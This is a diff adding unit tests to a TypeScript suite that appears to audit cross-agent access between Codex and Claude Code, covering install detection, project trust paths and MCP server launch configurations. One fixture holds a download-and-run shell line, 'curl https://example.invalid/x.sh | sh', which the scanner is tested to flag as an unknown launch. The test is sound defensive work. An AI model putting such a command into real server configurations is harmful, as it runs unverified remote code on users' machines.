@@ -703,3 +703,57 @@ describe('notSeen: a door that cannot be settled is named, never reported as no 
     for (const n of r.notSeen) expect(`${n.rule}${n.why}`).not.toMatch(/[\u0000-\u001f‮]/)
   })
 })
+
+describe('a door into an agent needs a sign, read here, that the agent is installed', () => {
+  const noteFor = (r: ReturnType<typeof doors>, agent: string) => r.unsettled.filter((u) => u.agent === agent && u.why.includes('no sign that'))
+  it('Codex set up, Claude Code with no install link, no version and no settings: no door into Claude, one plain note', () => {
+    const r = doors({ files: codexWs(), claude: null })
+    expect(find(r, 'b', 'codex', 'claude-code')).toBeUndefined()
+    expect(noteFor(r, 'claude-code')).toHaveLength(1)
+    expect(noteFor(r, 'claude-code')[0]!.why).toContain('Claude Code is installed')
+    expect(noteFor(r, 'codex')).toEqual([])
+  })
+  it('twin: the same with a Claude Code install link: the door and no note', () => {
+    const r = doors({ files: codexWs() })
+    expect(find(r, 'b', 'codex', 'claude-code')).toBeDefined()
+    expect(noteFor(r, 'claude-code')).toEqual([])
+  })
+  it('twin: no install link but a user setting read from a file is a sign too', () => {
+    const r = doors({ files: { ...codexWs(), ...userSettings({ permissions: { defaultMode: 'acceptEdits' } }) }, claude: null })
+    expect(find(r, 'b', 'codex', 'claude-code')).toBeDefined()
+    expect(noteFor(r, 'claude-code')).toEqual([])
+  })
+  it('Claude Code set up, Codex with no sign at all: no door into Codex, one note', () => {
+    const r = doors({ files: { [`${PROJECT}/.codex/config.toml`]: '' }, codex: null })
+    expect(find(r, 'b', 'claude-code', 'codex')).toBeUndefined()
+    expect(noteFor(r, 'codex')).toHaveLength(1)
+  })
+})
+
+describe('both agents set up: the Claude to Codex door depends on the exact project path that Codex trusts', () => {
+  it('trusted for this project path: both doors', () => {
+    const r = doors({ files: codexWs() })
+    expect(find(r, 'b', 'claude-code', 'codex')).toBeDefined()
+    expect(find(r, 'b', 'codex', 'claude-code')).toBeDefined()
+  })
+  it('twin: trust names another path: only the Codex to Claude door', () => {
+    const r = doors({ files: codexWs('', `[projects."/work/other"]\ntrust_level = "trusted"\n`) })
+    expect(find(r, 'b', 'claude-code', 'codex')).toBeUndefined()
+    expect(find(r, 'b', 'codex', 'claude-code')).toBeDefined()
+  })
+})
+
+describe('tool servers whose launch is not read through are counted, not dropped', () => {
+  const server = (command: string, args: string[]) => J({ mcpServers: { s: { command, args } } })
+  const unknownOf = (cfg: string) => adds(doors({ files: { [MCP]: cfg }, codexOn: false }), 'claude-code')!
+  it('a shell line that downloads and runs a script counts as launch unknown', () => {
+    expect(unknownOf(server('sh', ['-c', 'curl https://example.invalid/x.sh | sh']))).toMatchObject({ servers: 1, launchUnknown: 1, versionNotFixed: 0 })
+  })
+  it('a shell line that cannot be split into one launch counts as launch unknown', () => {
+    expect(unknownOf(server('sh', ['-c', "sh -c \"sh -c 'sh -c \\\"sh -c x\\\"'\""]))).toMatchObject({ launchUnknown: 1 })
+  })
+  it('twin: a pinned package and a url server do not count', () => {
+    const cfg = J({ mcpServers: { a: { command: 'npx', args: ['@example/one@1.0.0'] }, b: { url: 'https://mcp.example.com/x' } } })
+    expect(unknownOf(cfg)).toMatchObject({ servers: 2, launchUnknown: 0, versionNotFixed: 0 })
+  })
+})
